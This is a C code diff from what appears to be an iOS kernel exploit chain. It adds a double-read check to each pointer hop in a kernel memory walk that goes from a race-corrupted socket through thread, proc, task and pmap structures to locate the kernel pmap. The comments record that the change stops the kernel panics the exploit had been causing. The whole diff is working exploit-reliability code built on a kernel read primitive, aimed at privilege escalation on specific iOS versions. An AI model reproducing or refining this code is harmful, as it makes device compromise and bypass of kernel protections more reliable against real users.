@@ -39,6 +39,27 @@ static uint64_t ds_read_or_zero(uint64_t address) {
     return v;
 }
 
+/// Round 57: read a pointer hop TWICE and require both reads to agree before the
+/// value is ever used as a read base. The primitive is not fault-safe, so a single
+/// transient corruption (race noise on the corrupted socket) returning a
+/// garbage-but-plausible pointer is the one residual path to dereferencing an
+/// unmapped page and panicking ("Unexpected fault in kernel static region",
+/// panic-full x3 on 2026-12-07). Two independent reads agreeing turns that failure
+/// mode into a safe walk refusal. Used ONLY for pointer-valued hops that are later
+/// dereferenced; compare-only reads (links, backrefs) keep the single read.
+static uint64_t ds_read_ptr_checked(uint64_t address, const char *what) {
+    uint64_t a = 0, b = 0;
+    if (ds_kread64(address, &a) != 0) { return 0; }
+    if (ds_kread64(address, &b) != 0) { return 0; }
+    if (a != b) {
+        DS_LOG_ERR("chain: %s at %#llx unstable across two reads (%#llx vs %#llx) — refusing",
+                   what, (unsigned long long)address,
+                   (unsigned long long)a, (unsigned long long)b);
+        return 0;
+    }
+    return a;
+}
+
 static const uint64_t *ds_t_ro_candidates_for(const ds_branch *branch, size_t *count) {
     const char *name = branch->name;
     if (strcmp(name, "17.1-17.3") == 0) { *count = ds_t_ro_candidates_17_1_count; return ds_t_ro_candidates_17_1; }
@@ -53,13 +74,15 @@ static const uint64_t *ds_t_ro_candidates_for(const ds_branch *branch, size_t *c
 
 static uint64_t ds_find_self_proc(const ds_branch *branch) {
     const uint64_t control_pcb = ds_race_control_socket_pcb();
-    uint64_t control_addr = ds_read_or_zero(control_pcb + branch->engine.inpcb_inp_socket);
+    uint64_t control_addr = ds_read_ptr_checked(control_pcb + branch->engine.inpcb_inp_socket,
+                                                "inpcb.inp_socket");
     if (!ds_kaddr_plausible(control_addr)) {
         DS_LOG_ERR("chain: inpcb.inp_socket = %#llx not a kernel pointer", (unsigned long long)control_addr);
         return 0;
     }
 
-    uint64_t self_thread = ds_read_or_zero(control_addr + branch->engine.socket_so_background);
+    uint64_t self_thread = ds_read_ptr_checked(control_addr + branch->engine.socket_so_background,
+                                               "socket.so_background_thread");
     if (!ds_kaddr_plausible(self_thread)) {
         DS_LOG_ERR("chain: socket.so_background_thread = %#llx not a kernel pointer", (unsigned long long)self_thread);
         return 0;
@@ -69,10 +92,11 @@ static uint64_t ds_find_self_proc(const ds_branch *branch) {
     const uint64_t *cands = ds_t_ro_candidates_for(branch, &cand_count);
     for (size_t i = 0; i < cand_count; i++) {
         if (ds_krw_faulted) { return 0; }
-        uint64_t t_ro = ds_read_or_zero(self_thread + cands[i]);
+        uint64_t t_ro = ds_read_ptr_checked(self_thread + cands[i], "thread.t_ro");
         if (!ds_kaddr_plausible(t_ro)) { continue; }
 
-        uint64_t proc = ds_read_or_zero(t_ro + branch->engine.thread_ro_proc);
+        uint64_t proc = ds_read_ptr_checked(t_ro + branch->engine.thread_ro_proc,
+                                            "thread_ro.proc");
         if (!ds_kaddr_plausible(proc)) { continue; }
 
         // INVARIANT: the proc's pid must be ours (a wrong offset simply will not match).
@@ -101,7 +125,8 @@ static uint64_t ds_find_self_proc(const ds_branch *branch) {
 // ── proc_ro: back-ref invariant ─────────────────────────────────────────
 
 static uint64_t ds_resolve_proc_ro(const ds_branch *branch, uint64_t self_proc) {
-    uint64_t proc_ro = ds_read_or_zero(self_proc + branch->structs.proc_p_proc_ro);
+    uint64_t proc_ro = ds_read_ptr_checked(self_proc + branch->structs.proc_p_proc_ro,
+                                           "proc.p_proc_ro");
     if (!ds_kaddr_plausible(proc_ro)) { return 0; }
     const uint64_t backref = ds_read_or_zero(proc_ro + branch->structs.proc_ro_pr_proc);
     if (backref != self_proc) {
@@ -116,7 +141,8 @@ static uint64_t ds_resolve_proc_ro(const ds_branch *branch, uint64_t self_proc) 
 
 static uint64_t ds_resolve_task(const ds_branch *branch, uint64_t self_proc, uint64_t self_proc_ro) {
     const uint64_t slot = (self_proc_ro != 0) ? self_proc_ro : self_proc;
-    uint64_t task = ds_read_or_zero(slot + branch->structs.proc_ro_pr_task);
+    uint64_t task = ds_read_ptr_checked(slot + branch->structs.proc_ro_pr_task,
+                                        "proc_ro.pr_task");
     return ds_kaddr_plausible(task) ? task : 0;
 }
 
@@ -164,8 +190,8 @@ static bool ds_user_map_links_ok(uint64_t map) {
 static bool ds_pmap_root_pair_ok(uint64_t pmap, uint64_t *out_bias, const char **why) {
     *why = "implausible";
     if (!ds_kaddr_plausible(pmap)) { return false; }
-    uint64_t tte = ds_read_or_zero(pmap + 0x00);
-    uint64_t ttep = ds_read_or_zero(pmap + 0x08);
+    uint64_t tte = ds_read_ptr_checked(pmap + 0x00, "pmap.tte");
+    uint64_t ttep = ds_read_ptr_checked(pmap + 0x08, "pmap.ttep");
     DS_LOG("chain: pmap %#llx tte %#llx ttep %#llx",
            (unsigned long long)pmap, (unsigned long long)tte, (unsigned long long)ttep);
     *why = "tte not a kernel VA";
@@ -195,7 +221,7 @@ static uint64_t ds_resolve_pmap(const ds_branch *branch, uint64_t task,
     for (size_t m = 0; m < ds_task_map_count; m++) {
         if (ds_krw_faulted) { return 0; }
         const uint64_t map_off = ds_task_map_candidates[m];
-        const uint64_t map = ds_read_or_zero(task + map_off);
+        const uint64_t map = ds_read_ptr_checked(task + map_off, "task.map");
         if (!ds_kaddr_plausible(map)) {
             DS_LOG("chain: task.map@0x%llx = %#llx implausible",
                    (unsigned long long)map_off, (unsigned long long)map);
@@ -205,7 +231,7 @@ static uint64_t ds_resolve_pmap(const ds_branch *branch, uint64_t task,
 
         for (size_t p = 0; p < ds_map_pmap_count; p++) {
             if (ds_krw_faulted) { return 0; }
-            const uint64_t pmap = ds_read_or_zero(map + ds_map_pmap_candidates[p]);
+            const uint64_t pmap = ds_read_ptr_checked(map + ds_map_pmap_candidates[p], "map.pmap");
             const char *why = "";
             uint64_t bias = 0;
             if (ds_pmap_root_pair_ok(pmap, &bias, &why)) {
@@ -266,7 +292,7 @@ typedef struct ds_pmap_candidate {
 /// geometry fails safely instead of panicking). Only a true kernel pmap passes.
 static bool ds_test_kernel_pmap(uint64_t pmap, uint64_t bias, uint64_t probe_va,
                                 ds_pmap_candidate *out) {
-    uint64_t root_va = ds_read_or_zero(pmap + 0x00);
+    uint64_t root_va = ds_read_ptr_checked(pmap + 0x00, "pmap.tte");
     if (!ds_kernel_va(root_va)) { return false; }
 
     const ds_geometry *candidates[2] = { &ds_geometry_subpage_l1, &ds_geometry_full_l1 };
@@ -293,7 +319,7 @@ static bool ds_kernel_task_scan(uint64_t task, uint64_t probe_va,
     for (size_t m = 0; m < ds_task_map_count; m++) {
         if (ds_krw_faulted) { return false; }
         const uint64_t map_off = ds_task_map_candidates[m];
-        const uint64_t map = ds_read_or_zero(task + map_off);
+        const uint64_t map = ds_read_ptr_checked(task + map_off, "task.map");
         if (!ds_kaddr_plausible(map)) { continue; }
         const uint64_t start = ds_read_or_zero(map + 0x20);
         const uint64_t end = ds_read_or_zero(map + 0x28);
@@ -304,7 +330,7 @@ static bool ds_kernel_task_scan(uint64_t task, uint64_t probe_va,
         if (!ds_kernel_va(start) || end <= start) { continue; }
         for (size_t p = 0; p < ds_map_pmap_count; p++) {
             if (ds_krw_faulted) { return false; }
-            const uint64_t pmap = ds_read_or_zero(map + ds_map_pmap_candidates[p]);
+            const uint64_t pmap = ds_read_ptr_checked(map + ds_map_pmap_candidates[p], "map.pmap");
             const char *why = "";
             uint64_t bias = 0;
             if (!ds_pmap_root_pair_ok(pmap, &bias, &why)) {
@@ -339,7 +365,8 @@ static bool ds_find_kernel_pmap(uint64_t self_task,
         uint64_t cur = self_task;
         for (uint32_t step = 0; step < DS_TASKS_MAX_WALK; step++) {
             if (ds_krw_faulted) { return false; }
-            const uint64_t next = ds_read_or_zero(cur + link_off);
+            const uint64_t next = ds_read_ptr_checked(cur + link_off,
+                                                      d == 0 ? "tasks.next" : "tasks.prev");
             if (!ds_kaddr_plausible(next) || next >= kernel_base) {
                 DS_LOG("chain: tasks walk dir %zu stopped at step %u: task %#llx "
                        "+0x%llx read %#llx (queue end, corrupt link, or sentinel — not read)",
